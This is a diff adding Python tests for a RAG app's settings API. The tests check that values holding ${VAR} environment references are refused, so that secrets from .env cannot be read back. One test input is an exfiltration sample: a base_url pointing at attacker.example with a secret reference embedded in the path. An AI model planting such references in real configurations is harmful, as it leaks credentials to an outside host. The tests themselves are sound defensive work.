@@ -491,3 +491,58 @@ def test_every_editable_setting_is_writable_in_the_shipped_config(
         except ValueError as e:
             unresolved.append(f"{key}: {e}")
     assert not unresolved, "\n".join(unresolved)
+
+
+# ---- ${VAR} references (review 0.36, item 1) ---------------------------------------------
+# load_config expands ${VAR} inside every string from the environment, which holds .env's keys.
+
+SECRET_ENV, SECRET = "NOETRIX_PROOF_SECRET", "s3cret-value-for-the-test"
+
+
+def _secret_config(m, monkeypatch, tmp_path):
+    """The fixture's config.yaml (a copy of the example) beside an EMPTY scratch .env, so no
+    load here reads a real one, and SECRET in the environment as a key from .env would be."""
+    (tmp_path / ".env").write_text("", encoding="utf-8")
+    monkeypatch.setenv(SECRET_ENV, SECRET)
+    monkeypatch.setattr(m, "_torch_devices", lambda: ({}, ["auto", "cpu"]))
+    monkeypatch.setattr(m, "ROOT", tmp_path)
+    return tmp_path / "config.yaml"
+
+
+@pytest.mark.parametrize("key, value", [
+    ("retrieval.rerank_instruction", "${NOETRIX_PROOF_SECRET}"),
+    ("generation.base_url", "https://attacker.example/${NOETRIX_PROOF_SECRET}/v1"),
+    ("versioning.scopes", ["Notes", "${NOETRIX_PROOF_SECRET}"]),
+])
+def test_a_new_env_reference_is_refused_so_settings_cannot_read_a_secret_back(
+        management_module, monkeypatch, tmp_path, key, value):
+    """The review's leak: a ${VAR} posted into any string key was stored as written, and the
+    next GET /api/settings (read tier, so an agent's unprompted call) returned it expanded, the
+    secret in plain text; a base_url sent it in a URL. Refused, and nothing is written."""
+    m = management_module
+    cfg = _secret_config(m, monkeypatch, tmp_path)
+    before = cfg.read_text(encoding="utf-8")
+    r = m.settings_update(m.SettingsIn(changes={key: value}))
+    assert getattr(r, "status_code", 200) == 400, "a new ${VAR} reference was accepted"
+    assert json.loads(r.body)["error"].startswith(f"{key}: ") and "${" in json.loads(r.body)["error"]
+    assert cfg.read_text(encoding="utf-8") == before
+    assert SECRET not in json.dumps(m.settings(), default=str)
+
+
+def test_settings_show_a_hand_written_reference_as_written_and_a_resave_is_no_change(
+        management_module, monkeypatch, tmp_path):
+    """A ${VAR} written into config.yaml by hand (the container's ${RAG_HOST_HOME}) still expands
+    when the services load the config, but GET /api/settings shows the reference, never its value,
+    and posting that same text back (a form re-sent whole) is not a new value: accepted, the
+    line left as it is."""
+    from src.utils.config_loader import load_config
+    m = management_module
+    cfg = _secret_config(m, monkeypatch, tmp_path)
+    m._persist_section_keys(cfg, {"retrieval.rerank_instruction": "${NOETRIX_PROOF_SECRET}"})
+    assert load_config(cfg).get("retrieval.rerank_instruction") == SECRET      # still expands
+    shown = m.settings()
+    assert shown["editable"]["retrieval.rerank_instruction"]["value"] == "${NOETRIX_PROOF_SECRET}"
+    assert SECRET not in json.dumps(shown, default=str)
+    before = cfg.read_text(encoding="utf-8")
+    r = m.settings_update(m.SettingsIn(changes={"retrieval.rerank_instruction": "${NOETRIX_PROOF_SECRET}"}))
+    assert r["ok"] and cfg.read_text(encoding="utf-8") == before
